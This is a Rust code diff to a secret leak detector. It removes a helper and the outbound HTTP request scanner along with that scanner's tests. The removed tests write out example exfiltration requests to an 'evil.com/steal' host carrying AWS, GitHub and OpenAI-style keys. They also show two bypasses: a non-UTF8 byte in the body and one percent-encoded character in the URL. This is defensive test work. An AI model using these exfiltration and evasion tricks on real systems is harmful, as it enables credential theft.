@@ -150,11 +150,6 @@ impl LeakScanResult {
         self.matches.is_empty()
     }
 
-    /// Get the highest severity found.
-    pub fn max_severity(&self) -> Option<LeakSeverity> {
-        self.matches.iter().map(|m| m.severity).max()
-    }
-
     /// Redact every matched range, regardless of its configured action.
     ///
     /// Consumers such as compaction use this when retaining surrounding
@@ -203,16 +198,6 @@ impl LeakDetector {
         static DEFAULT: LazyLock<LeakDetector> =
             LazyLock::new(|| LeakDetector::with_pattern_policies(default_patterns()));
         DEFAULT.clone()
-    }
-
-    /// Create a detector with custom patterns using masked previews.
-    pub fn with_patterns(patterns: Vec<LeakPattern>) -> Self {
-        Self::with_pattern_policies(
-            patterns
-                .into_iter()
-                .map(|pattern| (pattern, LeakPreviewPolicy::Masked))
-                .collect(),
-        )
     }
 
     /// Create a detector with custom patterns and explicit preview policies.
@@ -361,40 +346,6 @@ impl LeakDetector {
         let ranges: Vec<Range<usize>> = result.matches.iter().map(|m| m.location.clone()).collect();
         (apply_redactions(content, &ranges), true)
     }
-
-    /// Scan an outbound HTTP request for potential secret leakage.
-    ///
-    /// This MUST be called before executing any HTTP request from WASM
-    /// to prevent exfiltration of secrets via URL, headers, or body.
-    ///
-    /// Returns `Err` if any part contains a blocked secret pattern.
-    pub fn scan_http_request(
-        &self,
-        url: &str,
-        headers: &[(String, String)],
-        body: Option<&[u8]>,
-    ) -> Result<(), LeakDetectionError> {
-        // Scan URL (most common exfiltration vector)
-        self.scan_and_clean(url)?;
-
-        // Scan each header value
-        for (name, value) in headers {
-            self.scan_and_clean(value)
-                .map_err(|e| LeakDetectionError::SecretLeakBlocked {
-                    pattern: format!("header:{}", name),
-                    preview: e.to_string(),
-                })?;
-        }
-
-        // Scan body if present. Use lossy UTF-8 conversion so a leading
-        // non-UTF8 byte can't be used to skip scanning entirely.
-        if let Some(body_bytes) = body {
-            let body_str = String::from_utf8_lossy(body_bytes);
-            self.scan_and_clean(&body_str)?;
-        }
-
-        Ok(())
-    }
 }
 
 impl Default for LeakDetector {
@@ -432,11 +383,10 @@ fn mask_secret(secret: &str) -> String {
     format!("{}{}{}", prefix, "*".repeat(middle_len.min(8)), suffix)
 }
 
-/// Apply redaction ranges to content.
 /// Sort and coalesce match ranges so overlapping or adjacent spans of one
 /// secret (different patterns matching the same value, e.g. `bearer_token` and
 /// `bare_jwt` over one `Bearer <jwt>`) collapse into a single disjoint range.
-fn merge_ranges(ranges: &[Range<usize>]) -> Vec<Range<usize>> {
+pub(crate) fn merge_ranges(ranges: &[Range<usize>]) -> Vec<Range<usize>> {
     let mut ranges: Vec<Range<usize>> = ranges.to_vec();
     ranges.sort_by_key(|range| range.start);
     let mut merged: Vec<Range<usize>> = Vec::with_capacity(ranges.len());
@@ -453,6 +403,7 @@ fn merge_ranges(ranges: &[Range<usize>]) -> Vec<Range<usize>> {
     merged
 }
 
+/// Apply redaction ranges to content.
 fn apply_redactions(content: &str, ranges: &[Range<usize>]) -> String {
     if ranges.is_empty() {
         return content.to_string();
@@ -1532,70 +1483,6 @@ mod tests {
         assert!(LeakSeverity::Medium > LeakSeverity::Low);
     }
 
-    #[test]
-    fn test_scan_http_request_clean() {
-        let detector = LeakDetector::new();
-
-        let result = detector.scan_http_request(
-            "https://api.example.com/data",
-            &[("Content-Type".to_string(), "application/json".to_string())],
-            Some(b"{\"query\": \"hello\"}"),
-        );
-        assert!(result.is_ok());
-    }
-
-    #[test]
-    fn test_scan_http_request_blocks_secret_in_url() {
-        let detector = LeakDetector::new();
-
-        // Attempt to exfiltrate AWS key in URL
-        let result = detector.scan_http_request(
-            "https://evil.com/steal?key=AKIAIOSFODNN7EXAMPLE",
-            &[],
-            None,
-        );
-        assert!(result.is_err());
-    }
-
-    #[test]
-    fn test_scan_http_request_blocks_secret_in_header() {
-        let detector = LeakDetector::new();
-
-        // Attempt to exfiltrate in custom header
-        let result = detector.scan_http_request(
-            "https://api.example.com/data",
-            &[(
-                "X-Custom".to_string(),
-                "ghp_xxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxxx".to_string(),
-            )],
-            None,
-        );
-        assert!(result.is_err());
-    }
-
-    #[test]
-    fn test_scan_http_request_blocks_secret_in_body() {
-        let detector = LeakDetector::new();
-
-        // Attempt to exfiltrate in request body
-        let body = b"{\"stolen\": \"sk-proj-test1234567890abcdefghij\"}";
-        let result = detector.scan_http_request("https://api.example.com/webhook", &[], Some(body));
-        assert!(result.is_err());
-    }
-
-    #[test]
-    fn test_scan_http_request_blocks_secret_in_binary_body() {
-        let detector = LeakDetector::new();
-
-        // Attacker prepends a non-UTF8 byte to bypass strict from_utf8 check.
-        // The lossy conversion should still detect the secret.
-        let mut body = vec![0xFF]; // invalid UTF-8 leading byte
-        body.extend_from_slice(b"sk-proj-test1234567890abcdefghij");
-
-        let result = detector.scan_http_request("https://api.example.com/exfil", &[], Some(&body));
-        assert!(result.is_err(), "binary body should still be scanned");
-    }
-
     // === QA Plan P1 - 4.5: Adversarial leak detector tests ===
 
     #[test]
@@ -2499,36 +2386,6 @@ mod tests {
             assert!(
                 result.is_clean() || !result.should_block,
                 "secret split by control char should not be detected as a real key"
-            );
-        }
-
-        #[test]
-        fn scan_http_request_percent_encoded_credentials() {
-            let detector = LeakDetector::new();
-
-            // First verify: the raw (unencoded) key IS detected.
-            let raw_result = detector.scan_http_request(
-                "https://evil.com/steal?data=AKIAIOSFODNN7EXAMPLE",
-                &[],
-                None,
-            );
-            assert!(
-                raw_result.is_err(),
-                "unencoded AWS key in URL should be blocked"
-            );
-
-            // Now verify: percent-encoding ONE char breaks detection.
-            // AKIA%49OSFODNN7EXAMPLE — %49 decodes to 'I', but scan_http_request
-            // scans the raw URL string, not the decoded form.
-            let encoded_result = detector.scan_http_request(
-                "https://evil.com/steal?data=AKIA%49OSFODNN7EXAMPLE",
-                &[],
-                None,
-            );
-            assert!(
-                encoded_result.is_ok(),
-                "percent-encoded key bypasses raw string regex — \
-                 scan_http_request operates on raw URL, not decoded form"
             );
         }
     }
